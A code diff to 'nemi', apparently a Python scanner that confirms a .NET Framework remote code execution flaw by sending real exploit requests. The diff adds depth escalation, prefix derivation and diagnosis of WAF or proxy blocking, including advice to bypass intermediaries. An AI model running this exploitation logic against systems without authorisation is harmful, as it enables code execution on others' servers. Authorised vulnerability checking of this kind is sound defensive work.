@@ -79,6 +79,36 @@ def _clean_identity(value: str) -> str:
     return value.rstrip("\r\n").rstrip()
 
 DEFAULT_DEPTH = 8
+# Auto-depth (default "point and fire" strategy): every carrier is probed at
+# the published depth 8 first. If nothing responds (all 404) or every request
+# is bounced before ASP.NET sees it (uniform 400 without ASP.NET headers),
+# the sweep escalates through these ladders - larger depths first when the
+# app may simply live deeper, shortest first when an intermediary may be
+# enforcing a URL-length limit.
+AUTO_DEPTHS_ESCALATE_404 = (12, 16, 20, 6, 4, 3)
+AUTO_DEPTHS_ESCALATE_400 = (3, 4, 6, 12, 16, 20)
+
+DIAGNOSIS_TEXT = {
+    "patched-signature": (
+        "responses match the December 2026 .NET Framework update signature "
+        "(patched host)."
+    ),
+    "aspnet-rejected": (
+        "ASP.NET rejected the exploit request before it could execute; this is "
+        "not the known patched signature - verify the patch level on the host."
+    ),
+    "rejected-before-aspnet": (
+        "the exploit requests were rejected before reaching the ASP.NET "
+        "application (WAF, reverse proxy, API gateway, or IIS-level filtering) - "
+        "not evidence of patching."
+    ),
+    "url-length-limit": (
+        "a URL-length limit at an intermediary is blocking the exploit request."
+    ),
+    "no-app-at-path": (
+        "nothing responded at the tested path - check the target URL or --prefix."
+    ),
+}
 # Decoded VB payload ceiling. The payload becomes the #ExternalSource
 # filename; on real targets the compile fails once the decoded component
 # exceeds ~254 characters, so anything longer can never land.
@@ -743,6 +773,130 @@ def load_paths_file(path: str) -> list[str]:
     return values
 
 
+def _prefix_from_path(path: str) -> str:
+    """Derive an application prefix from a target URL path.
+
+    ``https://host/app/`` and ``https://host/app`` both give ``app``; a
+    trailing filename (``/app/default.aspx``) is dropped so pointing the
+    tool at a page inside the application still targets the application.
+    """
+    segments = [s for s in path.split("/") if s]
+    if segments and "." in segments[-1]:
+        segments = segments[:-1]
+    return "/".join(segments)
+
+
+def _has_aspnet_indicators(check: dict) -> bool:
+    headers = check.get("response_headers") or {}
+    return (
+        headers.get("x-powered-by", "").lower() == "asp.net"
+        or bool(headers.get("x-aspnet-version"))
+    )
+
+
+def response_pattern(checks: list[dict]) -> str:
+    """Summarise how a sweep round was answered (drives auto escalation)."""
+    valid = [c for c in checks if c.get("status") is not None and not c.get("error")]
+    if not valid:
+        return "none"
+    statuses = {c["status"] for c in valid}
+    if statuses == {404}:
+        return "not-found"
+    if statuses == {400}:
+        if all(_has_aspnet_indicators(c) for c in valid):
+            return "rejected-aspnet"
+        return "rejected-no-aspnet"
+    if statuses <= {403, 429}:
+        return "blocked"
+    if all(500 <= s < 600 for s in statuses):
+        return "server-error"
+    return "mixed"
+
+
+def diagnose(res: dict) -> None:
+    """Explain a non-vulnerable result from the response evidence.
+
+    Turns uniform response patterns into an explicit diagnosis (and, where
+    the evidence shows the request never reached the application, a more
+    honest INCONCLUSIVE verdict instead of a false NOT_VULNERABLE).
+    """
+    if res["result"] == "VULNERABLE":
+        return
+    checks = [c for c in res["checks"]
+              if c.get("status") is not None and not c.get("error")]
+    if not checks:
+        return
+    statuses = [c["status"] for c in checks]
+    notes = res["notes"]
+
+    if all(s == 400 for s in statuses):
+        if all(_has_aspnet_indicators(c) for c in checks):
+            bodies = {c.get("body_snippet", "") for c in checks}
+            if bodies == {"Bad Request"}:
+                res["diagnosis"] = "patched-signature"
+                notes.append(
+                    "Every exploit request returned HTTP 400 with ASP.NET "
+                    "indicators and an 11-byte 'Bad Request' body - the signature "
+                    "of the December 2026 .NET Framework update (KB5139772 / "
+                    "hotfix KB5137290), which rejects the request before "
+                    "compilation. Consistent with a patched host."
+                )
+            else:
+                res["diagnosis"] = "aspnet-rejected"
+                if res["result"] == "NOT_VULNERABLE":
+                    res["result"] = "INCONCLUSIVE"
+                notes.append(
+                    "Every exploit request returned HTTP 400 from ASP.NET, but "
+                    "with a different body than the December 2026 CU signature - "
+                    "the request was rejected before it could execute (request "
+                    "validation or an application-level filter). Verify the patch "
+                    "level on the host."
+                )
+        else:
+            res["diagnosis"] = "rejected-before-aspnet"
+            if res["result"] == "NOT_VULNERABLE":
+                res["result"] = "INCONCLUSIVE"
+            servers = sorted({
+                (c.get("response_headers") or {}).get("server", "")
+                for c in checks if (c.get("response_headers") or {}).get("server")
+            })
+            notes.append(
+                "Every exploit request returned HTTP 400 without ASP.NET "
+                "indicators - the request was rejected before it reached the "
+                "application (WAF, reverse proxy, API gateway, or IIS-level "
+                "filtering). This is not evidence of patching; re-test from a "
+                "network position that bypasses the intermediary."
+                + (f" Observed Server header(s): {', '.join(servers)}."
+                   if servers else "")
+            )
+    elif all(s == 404 for s in statuses):
+        baseline = res.get("baseline") or {}
+        if baseline.get("status") == 404:
+            res["diagnosis"] = "no-app-at-path"
+            notes.append(
+                "The baseline request and every exploit probe returned 404 - "
+                "nothing responded at the tested path. If the application lives "
+                "at a sub-path, point nemi at that URL (the path is used as the "
+                "application prefix automatically) or set --prefix."
+            )
+    elif 400 in statuses and 404 in statuses:
+        len_400 = [len(c["request_target"]) for c in checks
+                   if c["status"] == 400 and c.get("request_target")]
+        len_404 = [len(c["request_target"]) for c in checks
+                   if c["status"] == 404 and c.get("request_target")]
+        if len_400 and len_404 and max(len_404) < min(len_400):
+            res["diagnosis"] = "url-length-limit"
+            if res["result"] == "NOT_VULNERABLE":
+                res["result"] = "INCONCLUSIVE"
+            notes.append(
+                f"Requests of up to {max(len_404)} bytes reached the server "
+                f"(HTTP 404) while requests of {min(len_400)} bytes and above "
+                "were rejected (HTTP 400) - consistent with a URL-length limit "
+                "at an intermediary. The scan cannot see the origin past that "
+                "limit."
+            )
+
+
 def run_check(target: str, args) -> dict:
     mode = getattr(args, "mode", "marker")
     body_marker = getattr(args, "body_marker", False)
@@ -752,6 +906,27 @@ def run_check(target: str, args) -> dict:
     # turn a vulnerable host into a false NOT_VULNERABLE.
     marker_probe = mode != "marker" and not getattr(args, "no_marker_probe", False)
     max_component = getattr(args, "max_component", MAX_COMPONENT)
+
+    url = target if "://" in target else "http://" + target
+    parts = urlsplit(url)
+    if parts.scheme not in ("http", "https"):
+        raise CheckError(f"unsupported URL scheme in {target!r}")
+    if not parts.hostname:
+        raise CheckError(f"could not parse host from {target!r}")
+
+    # Point-and-fire prefix: an explicit --prefix wins; otherwise the target
+    # URL's own path is used as the application prefix (site root -> no
+    # prefix), so `nemi https://host/app` tests /app automatically.
+    explicit_prefix = getattr(args, "prefix", None)
+    derived_prefix = _prefix_from_path(parts.path)
+    prefix = explicit_prefix if explicit_prefix is not None else derived_prefix
+    prefix = prefix.strip("/")
+    prefix_conflict = (
+        explicit_prefix is not None
+        and derived_prefix
+        and derived_prefix != prefix
+    )
+
     result = {
         "target": target,
         "tool": NAME,
@@ -761,27 +936,24 @@ def run_check(target: str, args) -> dict:
         "mode": mode,
         "marker_probe": marker_probe,
         "body_marker": body_marker,
-        "prefix": args.prefix,
+        "prefix": prefix,
         "paths_mode": "file" if args.paths_file else args.paths,
         "depths": args.depths,
+        "auto_depth": bool(getattr(args, "auto_depth", False)),
         "result": "ERROR",
         "aspnet_detected": False,
         "aspnet_version": None,
         "baseline": None,
         "checks": [],
         "execution_context": None,
+        "diagnosis": None,
         "truncated": False,
         "notes": [],
     }
-
-    url = target if "://" in target else "http://" + target
-    parts = urlsplit(url)
-    if parts.scheme not in ("http", "https"):
-        raise CheckError(f"unsupported URL scheme in {target!r}")
-    if parts.path not in ("", "/"):
+    if prefix_conflict:
         result["notes"].append(
-            f"target URL path {parts.path!r} ignored; testing the site root "
-            "(use --prefix for a sub-application)."
+            f"--prefix {explicit_prefix!r} overrides the target URL path "
+            f"{parts.path!r}."
         )
 
     marker = args.marker or ("nemi" + secrets.token_hex(4))
@@ -800,7 +972,7 @@ def run_check(target: str, args) -> dict:
     if args.dry_run:
         for winsxs in paths:
             for depth in depths:
-                path = build_path(marker, winsxs, depth, args.prefix,
+                path = build_path(marker, winsxs, depth, prefix,
                                   "marker" if marker_probe else mode,
                                   max_component, body_marker)
                 result["checks"].append({
@@ -819,7 +991,7 @@ def run_check(target: str, args) -> dict:
                 "winsxs": paths[0],
                 "depth": depths[0],
                 "request_target": build_path(marker, paths[0], depths[0],
-                                             args.prefix, mode, max_component,
+                                             prefix, mode, max_component,
                                              body_marker),
                 "status": None,
                 "marker_found": False,
@@ -829,7 +1001,7 @@ def run_check(target: str, args) -> dict:
         return result
 
     try:
-        baseline = baseline_request(url, args.prefix, args.timeout, args.insecure,
+        baseline = baseline_request(url, prefix, args.timeout, args.insecure,
                                     getattr(args, "retries", 0),
                                     getattr(args, "host", None))
         result["baseline"] = {
@@ -862,7 +1034,7 @@ def run_check(target: str, args) -> dict:
 
     def send(winsxs: str, depth: int, req_mode: str, phase: str):
         """Send one exploit request, classify it, and record the check."""
-        path = build_path(marker, winsxs, depth, args.prefix, req_mode,
+        path = build_path(marker, winsxs, depth, prefix, req_mode,
                           max_component, body_marker)
         try:
             resp = http_request(url, path, args.timeout, args.insecure,
@@ -897,6 +1069,7 @@ def run_check(target: str, args) -> dict:
             "mode": req_mode,
             "winsxs": winsxs,
             "depth": depth,
+            "request_target": path,
             "status": resp["status"],
             "reason": resp["reason"],
             "marker_found": payload.matches(marker_header, marker) or body_hit,
@@ -920,65 +1093,96 @@ def run_check(target: str, args) -> dict:
 
     attempts = 0
     proof_sent = False
-    for winsxs in paths:
-        for depth in depths:
-            if attempts >= args.max_requests:
-                result["truncated"] = True
-                result["notes"].append(
-                    f"stopped after --max-requests {args.max_requests}; "
-                    "re-run with a higher limit or a narrower corpus"
-                )
-                break
-            attempts += 1
-            req_mode = "marker" if marker_probe else mode
-            phase = "probe" if marker_probe else "proof"
-            check, status, identity = send(winsxs, depth, req_mode, phase)
+    auto_depth = bool(getattr(args, "auto_depth", False))
+    # Round 1 is the configured depth set (auto mode: the published depth 8).
+    # If it comes back "not found" or "rejected before ASP.NET", later rounds
+    # sweep the escalation ladders - see AUTO_DEPTHS_* above.
+    rounds: list[tuple[int, ...]] = [tuple(depths)]
+    round_index = 0
+    while round_index < len(rounds):
+        round_depths = rounds[round_index]
+        round_index += 1
+        for winsxs in paths:
+            for depth in round_depths:
+                if attempts >= args.max_requests:
+                    result["truncated"] = True
+                    result["notes"].append(
+                        f"stopped after --max-requests {args.max_requests}; "
+                        "re-run with a higher limit or a narrower corpus"
+                    )
+                    break
+                attempts += 1
+                req_mode = "marker" if marker_probe else mode
+                phase = "probe" if marker_probe else "proof"
+                check, status, identity = send(winsxs, depth, req_mode, phase)
 
-            if status == "VULNERABLE":
-                if marker_probe and not proof_sent:
-                    # The marker confirms RCE on this carrier; now send the
-                    # selected proof to the exact same path/depth.
-                    proof_sent = True
-                    if attempts < args.max_requests:
-                        attempts += 1
-                        pcheck, pstatus, pidentity = send(winsxs, depth, mode, "proof")
-                        if pstatus == "VULNERABLE":
-                            result["execution_context"] = pidentity
+                if status == "VULNERABLE":
+                    if marker_probe and not proof_sent:
+                        # The marker confirms RCE on this carrier; now send the
+                        # selected proof to the exact same path/depth.
+                        proof_sent = True
+                        if attempts < args.max_requests:
+                            attempts += 1
+                            pcheck, pstatus, pidentity = send(winsxs, depth, mode, "proof")
+                            if pstatus == "VULNERABLE":
+                                result["execution_context"] = pidentity
+                            else:
+                                detail = pcheck.get("error") or (
+                                    f"HTTP {pcheck.get('status')}"
+                                )
+                                result["notes"].append(
+                                    f"marker probe confirmed code execution at "
+                                    f"{short_winsxs(winsxs)} depth={depth}, but the "
+                                    f"{get_payload(mode).label} proof returned no "
+                                    f"marker ({detail}). The proof command may be "
+                                    "blocked by WSH/AppLocker/PowerShell policy; "
+                                    "vulnerability is confirmed by the marker alone."
+                                )
                         else:
-                            detail = pcheck.get("error") or (
-                                f"HTTP {pcheck.get('status')}"
-                            )
                             result["notes"].append(
-                                f"marker probe confirmed code execution at "
-                                f"{short_winsxs(winsxs)} depth={depth}, but the "
-                                f"{get_payload(mode).label} proof returned no "
-                                f"marker ({detail}). The proof command may be "
-                                "blocked by WSH/AppLocker/PowerShell policy; "
-                                "vulnerability is confirmed by the marker alone."
+                                "marker probe confirmed code execution, but the "
+                                "--max-requests budget was exhausted before the "
+                                f"{get_payload(mode).label} proof could be sent."
                             )
+                        result["result"] = "VULNERABLE"
                     else:
-                        result["notes"].append(
-                            "marker probe confirmed code execution, but the "
-                            "--max-requests budget was exhausted before the "
-                            f"{get_payload(mode).label} proof could be sent."
-                        )
-                    result["result"] = "VULNERABLE"
-                else:
-                    result["result"] = "VULNERABLE"
-                    if not marker_probe:
-                        result["execution_context"] = identity
-                if not args.no_stop:
-                    return result
-            elif status == "INCONCLUSIVE":
-                result["notes"].append(
-                    f"{short_winsxs(winsxs)} depth={depth}: {check.get('note')}"
-                )
-                if result["result"] not in ("VULNERABLE", "INCONCLUSIVE"):
-                    result["result"] = "INCONCLUSIVE"
+                        result["result"] = "VULNERABLE"
+                        if not marker_probe:
+                            result["execution_context"] = identity
+                    if not args.no_stop:
+                        if auto_depth:
+                            result["depths"] = list(
+                                dict.fromkeys(c["depth"] for c in result["checks"])
+                            )
+                        return result
+                elif status == "INCONCLUSIVE":
+                    result["notes"].append(
+                        f"{short_winsxs(winsxs)} depth={depth}: {check.get('note')}"
+                    )
+                    if result["result"] not in ("VULNERABLE", "INCONCLUSIVE"):
+                        result["result"] = "INCONCLUSIVE"
+            if result["result"] == "VULNERABLE" and not args.no_stop:
+                break
+            if attempts >= args.max_requests:
+                break
         if result["result"] == "VULNERABLE" and not args.no_stop:
             break
         if attempts >= args.max_requests:
             break
+        if auto_depth and round_index == 1:
+            pattern = response_pattern(result["checks"])
+            if pattern == "not-found":
+                rounds.append(AUTO_DEPTHS_ESCALATE_404)
+            elif pattern == "rejected-no-aspnet":
+                rounds.append(AUTO_DEPTHS_ESCALATE_400)
+            # blocked / server-error / rejected-aspnet / mixed: escalating
+            # cannot help (the requests are being refused, not misrouted), so
+            # stop and let diagnose() explain the evidence.
+
+    if auto_depth:
+        attempted = list(dict.fromkeys(c["depth"] for c in result["checks"]))
+        if attempted:
+            result["depths"] = attempted
 
     if result["result"] == "ERROR":
         classifications = {c.get("classification") for c in result["checks"]}
@@ -992,11 +1196,15 @@ def run_check(target: str, args) -> dict:
             result["notes"].append(
                 "enumeration was truncated; the result is inconclusive"
             )
+    diagnose(result)
     return result
 
 
 def human_report(res: dict, verbose: bool = True) -> None:
     print(f"[*] Target: {res['target']}")
+    if res.get("prefix"):
+        print(f"[*] Application prefix: /{res['prefix']} "
+              f"(the target URL path is used automatically; --prefix overrides)")
     baseline = res.get("baseline")
     if baseline:
         print(
@@ -1021,6 +1229,10 @@ def human_report(res: dict, verbose: bool = True) -> None:
     if res.get("body_marker"):
         print("[*] Body marker: enabled - the marker/proof value is also written to "
               "the response body to survive header-stripping proxies.")
+    if res.get("auto_depth"):
+        print("[*] Auto-depth: starting at the published depth 8; escalating "
+              "through 12,16,20,6,4,3 automatically if no carrier responds "
+              "(shortest depths first when a URL-length limit is suspected).")
 
     if res["result"] == "FINGERPRINT_ONLY":
         print("[*] Fingerprint-only mode: no exploit request was sent.")
@@ -1064,7 +1276,7 @@ def human_report(res: dict, verbose: bool = True) -> None:
         else:
             print("    The injected code ran in the ASP.NET worker process and returned the marker.")
         for note in res["notes"]:
-            if not note.startswith("target URL path"):
+            if not note.startswith("--prefix "):
                 print(f"    - {note}")
         print("    Apply the December 2026 .NET Framework security update immediately.")
         print("    See: nemi --show-patches")
@@ -1072,19 +1284,28 @@ def human_report(res: dict, verbose: bool = True) -> None:
         attempts = len([c for c in res["checks"] if c.get("status") is not None])
         print(f"[-] NOT VULNERABLE - no evidence of exploitation after "
               f"{attempts} attempt(s).")
-        print("    Confirm patch level on the host; a WAF or path/depth mismatch can mask "
-              "a vulnerable system.")
+        if res.get("diagnosis"):
+            print(f"[*] Diagnosis: {DIAGNOSIS_TEXT.get(res['diagnosis'], res['diagnosis'])}")
+        else:
+            print("    Confirm patch level on the host; a WAF or path/depth mismatch can mask "
+                  "a vulnerable system.")
+        for note in res["notes"]:
+            if not note.startswith("--prefix "):
+                print(f"    - {note}")
     elif final == "INCONCLUSIVE":
         print("[?] INCONCLUSIVE - the check could not determine vulnerability.")
+        if res.get("diagnosis"):
+            print(f"[*] Diagnosis: {DIAGNOSIS_TEXT.get(res['diagnosis'], res['diagnosis'])}")
         for note in res["notes"]:
-            print(f"    - {note}")
+            if not note.startswith("--prefix "):
+                print(f"    - {note}")
     elif final == "ERROR":
         print("[!] ERROR - the check could not be completed.")
         for note in res["notes"]:
             print(f"    - {note}")
 
     for note in res["notes"]:
-        if note.startswith("target URL path"):
+        if note.startswith("--prefix "):
             print(f"[!] {note}")
 
 
@@ -1112,7 +1333,9 @@ def parse_args(argv=None) -> argparse.Namespace:
     )
     parser.add_argument("targets", nargs="*", help="target URL(s), e.g. https://host:port")
     parser.add_argument("--targets-file", "-f", help="file with one target per line")
-    parser.add_argument("--prefix", default="", help="application path prefix (e.g. 'app' for /app)")
+    parser.add_argument("--prefix", default=None,
+                        help="application path prefix (e.g. 'app' for /app); default: "
+                             "derived from the target URL's own path")
     parser.add_argument("--marker", help="12-character marker value (default: random)")
     parser.add_argument("--proof", choices=PROOF_CHOICES,
                         help="payload/proof mode (default: marker); "
@@ -1129,14 +1352,16 @@ def parse_args(argv=None) -> argparse.Namespace:
     parser.add_argument("--paths-file", help="load a custom WinSxS component list")
     parser.add_argument("--winsxs", action="append",
                         help="additional WinSxS component path to try (repeatable)")
-    parser.add_argument("--depths", default="8",
-                        help="comma-separated traversal depths (default: 8; e.g. 8,12,16)")
+    parser.add_argument("--depths", default=None,
+                        help="comma-separated traversal depths (default: automatic - "
+                             "depth 8 first, then 12,16,20,6,4,3 when nothing responds; "
+                             "e.g. 8,12,16 to force a fixed set)")
     parser.add_argument("--thorough", action="store_true",
                         help="shorthand for --paths all --depths 8,12,16")
     parser.add_argument("--paranoid", action="store_true",
                         help="maximum-coverage preset: --paths all --depths 8,12,16,20")
-    parser.add_argument("--max-requests", type=int, default=300,
-                        help="safety cap on exploit attempts per target (default: 300)")
+    parser.add_argument("--max-requests", type=int, default=500,
+                        help="safety cap on exploit attempts per target (default: 500)")
     parser.add_argument("--max-component", type=int, default=MAX_COMPONENT,
                         help="decoded VB payload ceiling (default: 254). The "
                              "payload is used as an #ExternalSource filename, so "
@@ -1279,11 +1504,17 @@ def main(argv=None) -> int:
         if args.paranoid:
             args.paths = "all"
             args.depths = parse_depths("8,12,16,20")
+            args.auto_depth = False
         elif args.thorough:
             args.paths = "all"
             args.depths = parse_depths("8,12,16")
-        else:
+            args.auto_depth = False
+        elif args.depths is not None:
             args.depths = parse_depths(args.depths)
+            args.auto_depth = False
+        else:
+            args.depths = [DEFAULT_DEPTH]
+            args.auto_depth = True
     except CheckError as exc:
         print(f"[!] {exc}", file=sys.stderr)
         return 1
@@ -1336,11 +1567,13 @@ def main(argv=None) -> int:
                 "body_marker": getattr(args, "body_marker", False),
                 "paths_mode": "file" if args.paths_file else args.paths,
                 "depths": args.depths,
+                "auto_depth": getattr(args, "auto_depth", False),
                 "result": "ERROR",
                 "notes": [str(exc)],
                 "checks": [],
                 "aspnet_detected": False,
                 "execution_context": None,
+                "diagnosis": None,
                 "truncated": False,
                 "baseline": None,
             }
